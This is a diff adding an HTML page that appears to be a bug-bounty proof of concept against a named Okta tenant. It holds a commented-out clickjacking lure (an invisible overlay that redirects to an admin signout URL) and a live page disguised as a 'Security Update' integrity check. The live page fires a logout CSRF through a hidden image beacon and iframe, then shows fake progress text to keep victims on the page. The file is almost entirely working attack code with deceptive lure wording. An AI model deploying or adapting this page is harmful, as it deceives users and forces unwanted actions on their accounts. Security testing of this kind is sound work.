@@ -1,0 +1,98 @@
+<!-- <!DOCTYPE html>
+<html>
+<head>
+<style>
+html,body {
+  margin:0;
+  height:100%;
+}
+
+#lure {
+  position:fixed;
+  inset:0;
+  background:#fff;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  font-family:sans-serif;
+  z-index:1;
+}
+
+#trap {
+  position:fixed;
+  inset:0;
+  opacity:0;
+  z-index:10;
+}
+</style>
+</head>
+<body>
+
+<div id="lure">
+  <button>Refresh Session</button>
+</div>
+
+<div id="trap" onclick="attack()"></div>
+
+<script>
+function attack() {
+  window.location.href =
+    "https://trial-8641059.okta.com/login/admin/signout";
+    // https://trial-8641059.okta.com/user/settings/account#
+    // https://app.scaleft.com/l/bugcrowd-sudo/logout
+}
+</script>
+
+</body>
+</html> -->
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>System Maintenance</title>
+  <style>
+    body { font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; background: #f0f2f5; }
+    .card { padding: 40px; background: white; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); text-align: center; }
+    #status { color: #666; margin-top: 20px; }
+    .btn { background: #007dc1; color: white; padding: 12px 24px; border: none; border-radius: 4px; cursor: pointer; font-weight: bold; }
+  </style>
+</head>
+<body>
+
+<div class="card">
+  <h2>Security Update</h2>
+  <p>Please click to verify your workstation integrity.</p>
+  <button class="btn" onclick="stealthLogout()">Verify Integrity</button>
+  <div id="status"></div>
+</div>
+
+<script>
+  function stealthLogout() {
+    const target = "https://trial-8641059.okta.com/login/signout";
+    
+    // Method 1: The Image Beacon (Most Stealthy)
+    // The browser attempts to 'load' the logout URL as an image.
+    // It sends the session cookies, triggers the logout, and fails quietly.
+    const img = new Image();
+    img.src = target;
+
+    // Method 2: The Hidden Iframe (Cleanup)
+    // Create a hidden iframe, point it to logout, then remove it.
+    const ifr = document.createElement('iframe');
+    ifr.style.display = 'none';
+    ifr.src = target;
+    document.body.appendChild(ifr);
+
+    document.getElementById('status').innerText = "Verification in progress... 40%";
+    
+    // Optional: After a delay, tell them it's 'done' so they stay on your page
+    setTimeout(() => {
+        document.getElementById('status').innerText = "Verification Complete. You may close this tab.";
+    }, 2000);
+  }
+</script>
+
+</body>
+</html>
